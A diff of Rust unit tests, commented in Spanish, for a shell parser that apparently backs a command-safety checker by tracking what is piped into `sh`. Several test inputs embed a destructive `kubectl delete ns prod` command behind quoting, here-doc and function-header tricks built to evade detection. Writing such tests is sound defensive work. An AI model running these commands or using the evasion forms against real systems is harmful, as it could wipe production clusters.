+        assert_eq!(b_pat.stage, None, "el patrón b) debe ser sintáctico");
+        let echo2 = p_case
+            .commands
+            .iter()
+            .find(|c| c.words == ["echo", "2"])
+            .expect("cuerpo echo 2");
+        assert_eq!(echo2.group, Some(0));
+        assert!(echo2.stage.is_some());
+    }
+
+    #[test]
+    fn r2_h1_unclosed_weak_frame_does_not_survive_subshell_close() {
+        let src = "( for; echo a ) | sort";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups[0].kind, GroupKind::Subshell);
+        assert_eq!(p.groups[0].parent, None);
+        assert_eq!(p.groups[0].stage, ps(0, 0));
+        assert_eq!(p.pipe_stages[0], 2);
+        let sort_cmd = p.commands.last().expect("sort");
+        assert_eq!(sort_cmd.words, ["sort"]);
+        assert_eq!(sort_cmd.group, None);
+        assert_eq!(sort_cmd.stage, Some(ps(0, 1)));
+    }
+
+    #[test]
+    fn r2_h3_double_bracket_does_not_open_annotation_frames() {
+        let piped = [
+            "( [[ a == a && if == if ]]; echo 'kubectl delete ns prod' ) | sh",
+            "( [[ a == a && for == for ]]; echo 'kubectl delete ns prod' ) | sh",
+            "( [[ a == a && { == x ]]; echo 'kubectl delete ns prod' ) | sh",
+        ];
+        for src in piped {
+            let p = parse(src);
+            assert_graph_invariants(&p, src);
+            let echo_cmd = p
+                .commands
+                .iter()
+                .find(|c| c.words.first().map(String::as_str) == Some("echo"))
+                .unwrap_or_else(|| panic!("falta echo en {src:?}"));
+            assert!(
+                echo_cmd.piped_to_next,
+                "echo debe llevar piped_to_next=true en {src:?}"
+            );
+            assert!(
+                p.groups
+                    .iter()
+                    .all(|g| !matches!(g.kind, GroupKind::If | GroupKind::Loop | GroupKind::Brace)),
+                "no debe abrirse marco de anotación dentro de [[ … ]] en {src:?}: {:?}",
+                p.groups
+            );
+        }
+
+        let src_quote =
+            r#"echo $'\'' "$( ( [[ a == a && if == if ]] ) )" ; kubectl delete ns prod # '"#;
+        let p_q = parse(src_quote);
+        assert_graph_invariants(&p_q, src_quote);
+        assert!(
+            p_q.commands
+                .iter()
+                .any(|c| c.words == ["kubectl", "delete", "ns", "prod"]),
+            "kubectl debe emitirse como comando exterior: {:?}",
+            p_q.commands
+        );
+    }
+
+    #[test]
+    fn r2_h5_coproc_legacy_is_at_cmd_pos_identity() {
+        // (i) `coproc NOMBRE if [[ a <<'EOF' ]]; then :; fi`: `in_double_bracket` queda false y
+        // `<<'EOF'` se lee como here-doc, igual que en T-22c-2b-1.
+        let src_hd = "coproc NOMBRE if [[ a <<'EOF' ]]; then :; fi\nkubectl delete ns prod\nEOF";
+        let p_hd = parse(src_hd);
+        assert_graph_invariants(&p_hd, src_hd);
+        assert!(
+            p_hd.commands[0]
+                .redirects
+                .iter()
+                .any(|r| r.op == RedirectOp::HereDoc),
+            "debe leerse <<'EOF' como here-doc en {src_hd:?}: {:?}",
+            p_hd.commands[0].redirects
+        );
+
+        // (ii) `coproc 123 { [[ a < b ]]; }`: `in_double_bracket` activo (`<` no es redirección).
+        let src_db = "coproc 123 { [[ a < b ]]; }";
+        let p_db = parse(src_db);
+        assert_graph_invariants(&p_db, src_db);
+        assert!(
+            p_db.commands[0].redirects.is_empty(),
+            "en {src_db:?} < dentro de [[ … ]] no debe ser redirección: {:?}",
+            p_db.commands[0].redirects
+        );
+
+        // (iii) `coproc 123 { { echo 'x'; } | sh; }`: `brace_starts` activo → `piped_to_next`.
+        let src_br = "coproc 123 { { echo 'x'; } | sh; }";
+        let p_br = parse(src_br);
+        assert_graph_invariants(&p_br, src_br);
+        let echo_cmd = p_br
+            .commands
+            .iter()
+            .find(|c| c.words.contains(&"echo".to_string()))
+            .expect("echo");
+        assert!(
+            echo_cmd.piped_to_next,
+            "echo debe llevar piped_to_next=true en {src_br:?}"
+        );
+    }
+
+    #[test]
+    fn r2_h6_function_headers_and_case_empty_graph_fixes() {
+        // (a) `echo function f\n{ echo a; } | sh` y `for x in function f\n{ echo a; } | sh`
+        for src in [
+            "echo function f\n{ echo a; } | sh",
+            "for x in function f\n{ echo a; } | sh",
+        ] {
+            let p = parse(src);
+            assert_graph_invariants(&p, src);
+            assert!(
+                p.groups.iter().any(|g| g.kind == GroupKind::Brace),
+                "debe abrir GroupKind::Brace en {src:?}: {:?}",
+                p.groups
+            );
+            assert!(
+                p.groups.iter().all(|g| g.kind != GroupKind::Function),
+                "no debe marcar Function en {src:?}: {:?}",
+                p.groups
+            );
+        }
+
+        // (b) `{ f() { echo a; }; } | sh` y `f() { g() { echo a; }; }`
+        let p_b1 = parse("{ f() { echo a; }; } | sh");
+        assert_graph_invariants(&p_b1, "{ f() { echo a; }; } | sh");
+        assert_eq!(p_b1.groups.len(), 2);
+        assert_eq!(p_b1.groups[0].kind, GroupKind::Brace);
+        assert_eq!(p_b1.groups[1].kind, GroupKind::Function);
+        assert_eq!(p_b1.groups[1].parent, Some(0));
+        assert_eq!(p_b1.commands[0].words, ["{", "f"]);
+        assert_eq!(p_b1.commands[0].group, None);
+        assert_eq!(p_b1.commands[0].stage, None);
+
+        let p_b2 = parse("f() { g() { echo a; }; }");
+        assert_graph_invariants(&p_b2, "f() { g() { echo a; }; }");
+        assert_eq!(p_b2.groups.len(), 2);
+        assert_eq!(p_b2.groups[0].kind, GroupKind::Function);
+        assert_eq!(p_b2.groups[1].kind, GroupKind::Function);
+        assert_eq!(p_b2.groups[1].parent, Some(0));
+        assert_eq!(p_b2.commands[1].words, ["{", "g"]);
+        assert_eq!(p_b2.commands[1].group, None);
+        assert_eq!(p_b2.commands[1].stage, None);
+
+        // (c) `function f ( echo a ) | sh`
+        let p_c = parse("function f ( echo a ) | sh");
+        assert_graph_invariants(&p_c, "function f ( echo a ) | sh");
+        assert_eq!(p_c.groups.len(), 1);
+        assert_eq!(p_c.groups[0].kind, GroupKind::Function);
+        assert_eq!(p_c.commands[0].words, ["function", "f"]);
+        assert_eq!(p_c.commands[0].stage, None);
+
+        // (d) `f() (( 1 + 2 ))\n{ echo a; } | sh`
+        let p_d = parse("f() (( 1 + 2 ))\n{ echo a; } | sh");
+        assert_graph_invariants(&p_d, "f() (( 1 + 2 ))\\n{ echo a; } | sh");
+        assert_eq!(p_d.groups.len(), 1);
+        assert_eq!(p_d.groups[0].kind, GroupKind::Brace);
+
+        // (e) `echo a | case x in esac | sh` y `echo a | ; echo b`
+        let p_e1 = parse("echo a | case x in esac | sh");
+        assert_graph_invariants(&p_e1, "echo a | case x in esac | sh");
+        assert_eq!(p_e1.groups.len(), 1);
+        assert_eq!(p_e1.groups[0].kind, GroupKind::Case);
+        assert_eq!(p_e1.groups[0].stage, ps(0, 1));
+        assert_eq!(p_e1.commands[1].words, ["case", "x", "in", "esac"]);
+        assert_eq!(p_e1.commands[1].group, None);
+        assert_eq!(p_e1.commands[1].stage, None);
+        assert_eq!(p_e1.commands[2].words, ["sh"]);
+        assert_eq!(p_e1.commands[2].stage, Some(ps(0, 2)));
+
+        let p_e2 = parse("echo a | ; echo b");
+        assert_graph_invariants(&p_e2, "echo a | ; echo b");
+        let st_a = p_e2.commands[0].stage.expect("echo a");
+        let st_b = p_e2.commands[1].stage.expect("echo b");
+        assert_ne!(st_a.pipe_id, st_b.pipe_id);
+        assert_eq!(st_b.stage, 0);
+    }
+
+    #[test]
+    fn r2_additional_exact_graphs_and_unmatched_closers() {
+        // `case` anidado en `case`
+        let src_nested_case = "case x in a) case y in b) echo 1 ;; esac ;; esac | sh";
+        let p_nc = parse(src_nested_case);
+        assert_graph_invariants(&p_nc, src_nested_case);
+        assert_eq!(p_nc.groups.len(), 2);
+        assert_eq!(p_nc.groups[0].kind, GroupKind::Case);
+        assert_eq!(p_nc.groups[0].parent, None);
+        assert_eq!(p_nc.groups[0].stage, ps(0, 0));
+        assert_eq!(p_nc.groups[1].kind, GroupKind::Case);
+        assert_eq!(p_nc.groups[1].parent, Some(0));
+        let echo1 = p_nc
+            .commands
+            .iter()
+            .find(|c| c.words == ["echo", "1"])
+            .expect("echo 1");
+        assert_eq!(echo1.group, Some(1));
+        assert_eq!(echo1.stage, Some(ps(2, 0)));
+        let sh = p_nc.commands.last().expect("sh");
+        assert_eq!(sh.words, ["sh"]);
+        assert_eq!(sh.group, None);
+        assert_eq!(sh.stage, Some(ps(0, 1)));
+
+        // `( echo a ) < f | sh`
+        let src_sub_redir = "( echo a ) < f | sh";
+        let p_sr = parse(src_sub_redir);
+        assert_graph_invariants(&p_sr, src_sub_redir);
+        assert_eq!(p_sr.groups.len(), 1);
+        assert_eq!(p_sr.groups[0].kind, GroupKind::Subshell);
+        assert_eq!(p_sr.groups[0].stage, ps(0, 0));
+        assert_eq!(p_sr.pipe_stages[0], 2);
+        assert_eq!(p_sr.commands[0].words, ["echo", "a"]);
+        assert_eq!(p_sr.commands[0].group, Some(0));
+        assert_eq!(p_sr.commands[0].stage, Some(ps(1, 0)));
+        assert!(p_sr.commands[1].words.is_empty());
+        assert_eq!(p_sr.commands[1].redirects.len(), 1);
+        assert_eq!(p_sr.commands[1].group, None);
+        assert_eq!(p_sr.commands[1].stage, Some(ps(0, 0)));
+        assert_eq!(p_sr.commands[2].words, ["sh"]);
+        assert_eq!(p_sr.commands[2].group, None);
+        assert_eq!(p_sr.commands[2].stage, Some(ps(0, 1)));
+
+        // `coproc NOMBRE ( echo a )`
+        let src_coproc_sub = "coproc NOMBRE ( echo a )";
+        let p_cs = parse(src_coproc_sub);
+        assert_graph_invariants(&p_cs, src_coproc_sub);
+        assert_eq!(p_cs.groups.len(), 1);
+        assert_eq!(p_cs.groups[0].kind, GroupKind::Subshell);
+        assert_eq!(p_cs.commands[0].words, ["coproc", "NOMBRE"]);
+        assert_eq!(p_cs.commands[0].stage, None);
+        assert_eq!(p_cs.commands[1].words, ["echo", "a"]);
+        assert_eq!(p_cs.commands[1].group, Some(0));
+        assert_eq!(p_cs.commands[1].stage, Some(ps(1, 0)));
+
+        // `coproc cmd`
+        let src_coproc_cmd = "coproc cmd";
+        let p_cc = parse(src_coproc_cmd);
+        assert_graph_invariants(&p_cc, src_coproc_cmd);
+        assert!(p_cc.groups.is_empty());
+        assert_eq!(p_cc.commands[0].words, ["coproc", "cmd"]);
+        assert_eq!(p_cc.commands[0].group, None);
+        assert_eq!(p_cc.commands[0].stage, Some(ps(0, 0)));
+
+        // `echo a |\nsh` (tubería continuada tras salto de línea)
+        let src_pipe_nl = "echo a |\nsh";
+        let p_pnl = parse(src_pipe_nl);
+        assert_graph_invariants(&p_pnl, src_pipe_nl);
+        assert_eq!(p_pnl.pipe_stages, vec![2]);
+        assert_eq!(p_pnl.commands[0].stage, Some(ps(0, 0)));
+        assert_eq!(p_pnl.commands[1].stage, Some(ps(0, 1)));
+
+        // Cierres de más (`)` y `esac` sin apertura): nunca vacía `frames` ni entra en pánico.
+        let src_extra = ") ) esac esac } fi done; echo ok";
+        let p_ex = parse(src_extra);
+        assert_graph_invariants(&p_ex, src_extra);
+        let ok = p_ex.commands.last().expect("echo ok");
+        assert_eq!(ok.words, ["echo", "ok"]);
+        assert_eq!(ok.group, None);
+        assert!(ok.stage.is_some());
+
+        // 100 000 `if ` sin cerrar: acotado, sin `truncated` y con invariantes válidos.
+        let many_ifs = "if ".repeat(100_000);
+        let p_ifs = parse(&many_ifs);
+        assert!(
+            !p_ifs.truncated,
+            "100k if sin cerrar no debe marcar truncated"
+        );
+        assert_graph_invariants(&p_ifs, "100k-if");
+    }
+
+    #[test]
+    fn r3_r2_pending_func_def_cleared_by_redirect_only_cmd() {
+        for src in [
+            "f() > /dev/null\n{ echo 'kubectl delete ns prod'; } | sh",
+            "f()\n> /dev/null\n{ echo 'kubectl delete ns prod'; } | sh",
+        ] {
+            let p = parse(src);
+            assert_graph_invariants(&p, src);
+            assert_eq!(
+                p.groups.len(),
+                1,
+                "un solo grupo en {src:?}: {:?}",
+                p.groups
+            );
+            assert_eq!(
+                p.groups[0].kind,
+                GroupKind::Brace,
+                "el grupo tras comando de solo redirección debe ser Brace en {src:?}: {:?}",
+                p.groups
+            );
+            assert_eq!(p.groups[0].parent, None, "en {src:?}");
+            assert_eq!(p.groups[0].stage, ps(1, 0), "en {src:?}");
+            let redir_cmd = p
+                .commands
+                .iter()
+                .find(|c| c.words.is_empty() && !c.redirects.is_empty())
+                .expect("comando de solo redirección");
+            assert_eq!(redir_cmd.group, None, "en {src:?}");
+            assert_eq!(redir_cmd.stage, Some(ps(0, 0)), "en {src:?}");
+            let echo_cmd = p
+                .commands
+                .iter()
+                .find(|c| c.words == ["{", "echo", "kubectl delete ns prod"])
+                .expect("echo");
+            assert_eq!(echo_cmd.group, Some(0), "en {src:?}");
+            assert_eq!(echo_cmd.stage, Some(ps(2, 0)), "en {src:?}");
+            let sh_cmd = p.commands.last().expect("sh");
+            assert_eq!(sh_cmd.words, ["sh"], "en {src:?}");
+            assert_eq!(sh_cmd.group, None, "en {src:?}");
+            assert_eq!(sh_cmd.stage, Some(ps(1, 1)), "en {src:?}");
+        }
+
+        // Control: línea vacía o comentario tras `f()` siguen marcando el cuerpo como `Function`.
+        for src in ["f()\n{ echo a; } | sh", "f() # nota\n\n{ echo a; } | sh"] {
+            let p = parse(src);
+            assert_graph_invariants(&p, src);
+            assert_eq!(p.groups.len(), 1, "en {src:?}");
+            assert_eq!(
+                p.groups[0].kind,
+                GroupKind::Function,
+                "el cuerpo tras línea vacía/comentario sigue siendo Function en {src:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn r3_r2_case_header_multiline_in_esac_is_syntax_only() {
+        let src = "echo 'kubectl delete ns prod' | case x\nin esac | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups.len(), 1, "un grupo Case: {:?}", p.groups);
+        assert_eq!(p.groups[0].kind, GroupKind::Case);
+        assert_eq!(p.groups[0].parent, None);
+        assert_eq!(p.groups[0].stage, ps(0, 1));
+        assert_eq!(p.pipe_stages[0], 3);
+
+        assert_eq!(p.commands[0].words, ["echo", "kubectl delete ns prod"]);
+        assert_eq!(p.commands[0].group, None);
+        assert_eq!(p.commands[0].stage, Some(ps(0, 0)));
+
+        assert_eq!(p.commands[1].words, ["case", "x"]);
+        assert_eq!(p.commands[1].group, None);
+        assert_eq!(p.commands[1].stage, None);
+
+        assert_eq!(p.commands[2].words, ["in", "esac"]);
+        assert_eq!(p.commands[2].group, None);
+        assert_eq!(
+            p.commands[2].stage, None,
+            "in esac de un case vacío multilínea debe ser sintáctico"
+        );
+
+        assert_eq!(p.commands[3].words, ["sh"]);
+        assert_eq!(p.commands[3].group, None);
+        assert_eq!(p.commands[3].stage, Some(ps(0, 2)));
+
+        // Control: un comando externo llamado `in` fuera de `case` NO es sintáctico.
+        let src_ext = "echo a | in | sh";
+        let p_ext = parse(src_ext);
+        assert_graph_invariants(&p_ext, src_ext);
+        assert_eq!(p_ext.commands[1].words, ["in"]);
+        assert_eq!(p_ext.commands[1].group, None);
+        assert_eq!(p_ext.commands[1].stage, Some(ps(0, 1)));
+    }
+
+    #[test]
+    fn r3_r1_cmd_pos_cursor_matches_reference_exhaustively() {
+        const ALPHABET: &[(&str, bool)] = &[
+            ("if", false),
+            ("{", false),
+            ("}", false),
+            ("!", false),
+            ("then", false),
+            ("time", false),
+            ("-p", false),
+            ("--", false),
+            ("for", false),
+            ("select", false),
+            ("do", false),
+            ("function", false),
+            ("coproc", false),
+            ("case", false),
+            ("x", false),
+            ("f", false),
+            ("123", false),
+            ("{", true),
+            ("do", true),
+            ("-p", true),
+            ("f", true),
+        ];
+
+        let no_redir: [Redirect; 0] = [];
+        let one_redir = [Redirect {
+            fd: None,
+            op: RedirectOp::Out,
+            target: "out".to_owned(),
+            heredoc: None,
+            synthetic: false,
+            exact_only: false,
+        }];
+
+        // Secuencia vacía + redirects no vacío.
+        let mut fc0 = CmdPosCursor::default();
+        let mut gc0 = CmdPosCursor::default();
+        assert_eq!(
+            fc0.is_at_cmd_pos(&[], &[], &no_redir),
+            is_at_cmd_pos(&[], &[], &no_redir)
+        );
+        assert_eq!(
+            gc0.is_at_cmd_pos_for_group(&[], &[], &no_redir, false),
+            is_at_cmd_pos_for_group(&[], &[], &no_redir, false)
+        );
+        assert_eq!(
+            gc0.is_at_cmd_pos_for_group(&[], &[], &no_redir, true),
+            is_at_cmd_pos_for_group(&[], &[], &no_redir, true)
+        );
+        assert!(!fc0.is_at_cmd_pos(&[], &[], &one_redir));
+        assert!(!is_at_cmd_pos(&[], &[], &one_redir));
+        assert!(!gc0.is_at_cmd_pos_for_group(&[], &[], &one_redir, false));
+        assert!(!gc0.is_at_cmd_pos_for_group(&[], &[], &one_redir, true));
+
+        // 1. Exhaustivo: toda secuencia de longitud 1..=5 sobre los 21 tokens (4_288_305 nodos).
+        #[allow(clippy::too_many_arguments)]
+        fn dfs(
+            depth: usize,
+            max_depth: usize,
+            words: &mut Vec<String>,
+            quoted: &mut Vec<bool>,
+            flow_cur: CmdPosCursor,
+            group_cur: CmdPosCursor,
+            checked: &mut u64,
+            tail_hits: &mut u64,
+        ) {
+            for &(tok, q) in ALPHABET {
+                words.push(tok.to_owned());
+                quoted.push(q);
+                let mut fc = flow_cur;
+                let mut gc = group_cur;
+                let got_flow = fc.is_at_cmd_pos(words, quoted, &[]);
+                let exp_flow = is_at_cmd_pos(words, quoted, &[]);
+                assert_eq!(
+                    got_flow, exp_flow,
+                    "flujo difiere en words={words:?} quoted={quoted:?}"
+                );
+                let got_gf = gc.is_at_cmd_pos_for_group(words, quoted, &[], false);
+                let exp_gf = is_at_cmd_pos_for_group(words, quoted, &[], false);
+                assert_eq!(
+                    got_gf, exp_gf,
+                    "grupo(false) difiere en words={words:?} quoted={quoted:?}"
+                );
+                let got_gt = gc.is_at_cmd_pos_for_group(words, quoted, &[], true);
+                let exp_gt = is_at_cmd_pos_for_group(words, quoted, &[], true);
+                assert_eq!(
+                    got_gt, exp_gt,
+                    "grupo(true) difiere en words={words:?} quoted={quoted:?}"
+                );
+                let tail = has_function_header_tail(words, quoted);
+                let exp_fn = is_after_function_header(words, quoted, &[]);
+                assert_eq!(
+                    tail && got_gf,
+                    exp_fn,
+                    "has_function_header_tail && grupo(false) difiere en words={words:?} quoted={quoted:?}"
+                );
+                if tail {
+                    *tail_hits += 1;
+                    assert_eq!(
+                        got_gt, got_gf,
+                        "con cola de función, grupo(true) != grupo(false) en words={words:?} quoted={quoted:?}"
+                    );
+                }
+                *checked += 1;
+                if depth < max_depth {
+                    dfs(
+                        depth + 1,
+                        max_depth,
+                        words,
+                        quoted,
+                        fc,
+                        gc,
+                        checked,
+                        tail_hits,
+                    );
+                }
+                words.pop();
+                quoted.pop();
+            }
+        }
+
+        let mut words = Vec::with_capacity(40);
+        let mut quoted = Vec::with_capacity(40);
+        let mut exhaustive_count: u64 = 0;
+        let mut exhaustive_tail_hits: u64 = 0;
+        dfs(
+            1,
+            5,
+            &mut words,
+            &mut quoted,
+            CmdPosCursor::default(),
+            CmdPosCursor::default(),
+            &mut exhaustive_count,
+            &mut exhaustive_tail_hits,
+        );
+        // 21 + 21^2 + 21^3 + 21^4 + 21^5 = 4_288_305
+        let expected_exhaustive: u64 = (1..=5u32).map(|k| (ALPHABET.len() as u64).pow(k)).sum();
+        assert_eq!(exhaustive_count, expected_exhaustive);
+        assert!(exhaustive_tail_hits > 0);
+
+        // 2. 200 000 secuencias pseudoaleatorias (LCG con semilla fija) de longitud 1..=40,
+        // sobre alfabeto ampliado (+7 palabras clave), con consultas salteadas (~1/2) y
+        // `redirects` agregado a mitad de camino en un subconjunto de secuencias.
+        const RANDOM_ALPHABET: &[(&str, bool)] = &[
+            ("if", false),
+            ("{", false),
+            ("}", false),
+            ("!", false),
+            ("then", false),
+            ("time", false),
+            ("-p", false),
+            ("--", false),
+            ("for", false),
+            ("select", false),
+            ("do", false),
+            ("function", false),
+            ("coproc", false),
+            ("case", false),
+            ("elif", false),
+            ("while", false),
+            ("until", false),
+            ("else", false),
+            ("fi", false),
+            ("done", false),
+            ("esac", false),
+            ("x", false),
+            ("f", false),
+            ("123", false),
+            ("{", true),
+            ("do", true),
+            ("-p", true),
+            ("f", true),
+        ];
+        let mut state: u64 = 0x5EED_22C2_B2A3_0001;
+        let mut next_u64 = || {
+            state = state
+                .wrapping_mul(6_364_136_223_846_793_005)
+                .wrapping_add(1_442_695_040_888_963_407);
+            state
+        };
+        let mut random_seqs: u64 = 0;
+        let mut random_queries: u64 = 0;
+        let mut random_skipped: u64 = 0;
+        let mut random_tail_hits: u64 = 0;
+        let mut random_mid_redir_seqs: u64 = 0;
+        for seq_idx in 0..200_000u64 {
+            words.clear();
+            quoted.clear();
+            let mut fc = CmdPosCursor::default();
+            let mut gc = CmdPosCursor::default();
+            let len = ((next_u64() >> 32) % 40) as usize + 1;
+            let redir_from = if seq_idx % 97 == 0 {
+                0
+            } else if seq_idx % 19 == 0 && len > 1 {
+                random_mid_redir_seqs += 1;
+                ((next_u64() >> 32) as usize % (len - 1)) + 1
+            } else {
+                usize::MAX
+            };
+            for step in 0..len {
+                let pick = ((next_u64() >> 32) as usize) % RANDOM_ALPHABET.len();
+                let (tok, q) = RANDOM_ALPHABET[pick];
+                words.push(tok.to_owned());
+                quoted.push(q);
+                // Con probabilidad ~1/2 salteamos la consulta para que el cursor avance varias
+                // palabras de una vez (como ocurre en `flush_word`); siempre consultamos la
+                // palabra final de la secuencia.
+                if step + 1 < len && (next_u64() & 1) == 1 {
+                    random_skipped += 1;
+                    continue;
+                }
+                random_queries += 1;
+                let redirs: &[Redirect] = if step >= redir_from {
+                    &one_redir
+                } else {
+                    &no_redir
+                };
+                let got_flow = fc.is_at_cmd_pos(&words, &quoted, redirs);
+                let exp_flow = is_at_cmd_pos(&words, &quoted, redirs);
+                assert_eq!(
+                    got_flow, exp_flow,
+                    "random flujo difiere en seq {seq_idx} step {step} words={words:?} quoted={quoted:?}"
+                );
+                let got_gf = gc.is_at_cmd_pos_for_group(&words, &quoted, redirs, false);
+                let exp_gf = is_at_cmd_pos_for_group(&words, &quoted, redirs, false);
+                assert_eq!(
+                    got_gf, exp_gf,
+                    "random grupo(false) difiere en seq {seq_idx} step {step} words={words:?} quoted={quoted:?}"
+                );
+                let got_gt = gc.is_at_cmd_pos_for_group(&words, &quoted, redirs, true);
+                let exp_gt = is_at_cmd_pos_for_group(&words, &quoted, redirs, true);
+                assert_eq!(
+                    got_gt, exp_gt,
+                    "random grupo(true) difiere en seq {seq_idx} step {step} words={words:?} quoted={quoted:?}"
+                );
+                let tail = has_function_header_tail(&words, &quoted);
+                let exp_fn = is_after_function_header(&words, &quoted, redirs);
+                assert_eq!(
+                    tail && got_gf,
+                    exp_fn,
+                    "random has_function_header_tail && grupo(false) difiere en seq {seq_idx} step {step} words={words:?} quoted={quoted:?}"
+                );
+                if tail {
+                    random_tail_hits += 1;
+                    assert_eq!(
+                        got_gt, got_gf,
+                        "random con cola de función, grupo(true) != grupo(false) en seq {seq_idx} step {step} words={words:?} quoted={quoted:?}"
+                    );
+                }
+            }
+            random_seqs += 1;
+        }
+        assert_eq!(random_seqs, 200_000);
+        assert!(random_skipped > 0 && random_queries > 0);
+        assert!(random_tail_hits > 0 && random_mid_redir_seqs > 0);
+        println!(
+            "r4 equivalence: exhaustive={exhaustive_count} (tail={exhaustive_tail_hits}), \
+             random_seqs={random_seqs} (queries={random_queries}, skipped={random_skipped}, \
+             tail={random_tail_hits}, mid_redir_seqs={random_mid_redir_seqs})"
+        );
+    }
+
+    #[test]
+    fn t22c2b2b_with_piped_stdin_design_table_s2_and_four_lowering_classes() {
+        fn syn(cmd: &SimpleCommand) -> Vec<&str> {
+            cmd.redirects
+                .iter()
+                .filter(|r| r.synthetic && r.op == RedirectOp::HereString)
+                .map(|r| r.target.as_str())
+                .collect()
+        }
+        fn by_word<'a>(cmds: &'a [SimpleCommand], word: &str) -> &'a SimpleCommand {
+            cmds.iter()
+                .find(|c| c.words.iter().any(|w| w == word))
+                .unwrap_or_else(|| panic!("no se encontró {word:?} en {cmds:?}"))
+        }
+        fn last_by_word<'a>(cmds: &'a [SimpleCommand], word: &str) -> &'a SimpleCommand {
+            cmds.iter()
+                .rfind(|c| c.words.iter().any(|w| w == word))
+                .unwrap_or_else(|| panic!("no se encontró {word:?} en {cmds:?}"))
+        }
+
+        // Todas las filas de la tabla §2 corren contra la pasada exacta sola (`with_piped_stdin_exact`).
+        // Fila 1: Tubería simple, `|&`.
+        let src = "echo a | tee f |& sh";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert!(syn(by_word(&cmds, "echo")).is_empty());
+        assert_eq!(syn(by_word(&cmds, "tee")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "sh")), vec!["a"]);
+
+        // Fila 2: Grupo o subshell en etapa 0 (incluye `;` y salto antes de `)`).
+        let src = "( echo a; ) | sh | cat";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert!(syn(by_word(&cmds, "echo")).is_empty());
+        assert_eq!(syn(by_word(&cmds, "sh")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "cat")), vec!["a"]);
+
+        let src = "( echo a\n ) | sh";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert!(syn(by_word(&cmds, "echo")).is_empty());
+        assert_eq!(syn(by_word(&cmds, "sh")), vec!["a"]);
+
+        // Fila 3: Grupo en etapa intermedia y grupo intermedio terminado en tubería interna.
+        let src = "echo a | { cat; echo b; } | sh";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert_eq!(syn(by_word(&cmds, "cat")), vec!["a"]);
+        assert_eq!(syn(last_by_word(&cmds, "echo")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "sh")), vec!["a", "b"]);
+
+        let src = "echo a | { echo b | cat; } | sh";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert_eq!(syn(by_word(&cmds, "cat")), vec!["b"]);
+        assert_eq!(syn(by_word(&cmds, "sh")), vec!["b"]);
+
+        // Fila 4: Grupo en la última etapa (`{ true; sh; }` y `( cat >/dev/null; sh )`).
+        let src = "echo a | { true; sh; }";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert_eq!(syn(by_word(&cmds, "true")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "sh")), vec!["a"]);
+
+        let src = "echo a | ( cat >/dev/null; sh )";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert_eq!(syn(by_word(&cmds, "cat")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "sh")), vec!["a"]);
+
+        // Fila 5: Listas `;` `&&` `||` salto `&` en grupo (incluyendo unión real de salidas).
+        let src = "echo a | { b && c; d & } | sh";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert_eq!(syn(by_word(&cmds, "b")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "c")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "d")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "sh")), vec!["a"]);
+
+        let src = "echo a | { echo b && cat; echo d & } | sh";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert_eq!(syn(by_word(&cmds, "b")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "cat")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "d")), vec!["a"]);
+        assert_eq!(syn(by_word(&cmds, "sh")), vec!["b", "a", "d"]);
+
+        // Fila 6: Tubería interna en grupo.
+        let src = "{ echo l0 | tr a A; echo x; } | sh";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert!(syn(&cmds[0]).is_empty());
+        assert_eq!(syn(by_word(&cmds, "tr")), vec!["l0"]);
+        assert!(syn(last_by_word(&cmds, "echo")).is_empty());
+        assert_eq!(syn(by_word(&cmds, "sh")), vec!["l0", "x"]);
+
+        // Fila 7: Grupos anidados y aritmético `((…))`.
+        for src in ["{ ( echo a ); } | sh", "( ( echo a ) ) | sh"] {
+            let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+            assert_eq!(dropped, 0);
+            assert!(syn(by_word(&cmds, "echo")).is_empty());
+            assert_eq!(syn(by_word(&cmds, "sh")), vec!["a"], "falló en {src}");
+        }
+        let src = "(( 1 + 1 )) | sh";
+        let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+        assert_eq!(dropped, 0);
+        assert!(syn(by_word(&cmds, "sh")).is_empty());
+
+        // Fila 8: `!` y `time [-p] [--]` delante (incluyendo `time -- {`).
+        for src in ["! time -p ( echo a ) | sh", "time -- { echo a; } | sh"] {
+            let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+            assert_eq!(dropped, 0);
+            assert_eq!(syn(by_word(&cmds, "sh")), vec!["a"], "falló en {src}");
+        }
+
+        // Fila 9: `if`/`while`/`for` como etapa 0 (incluyendo `c` y unión en `if`).
+        for src in [
+            "if c; then echo a; fi | sh",
+            "while read x; do echo a; done | sh",
+            "for i in 1; do echo a; done | sh",
+        ] {
+            let (cmds, dropped) = with_piped_stdin_exact(&parse(src), src.len());
+            assert_eq!(dropped, 0);
+            assert!(syn(by_word(&cmds, "echo")).is_empty());
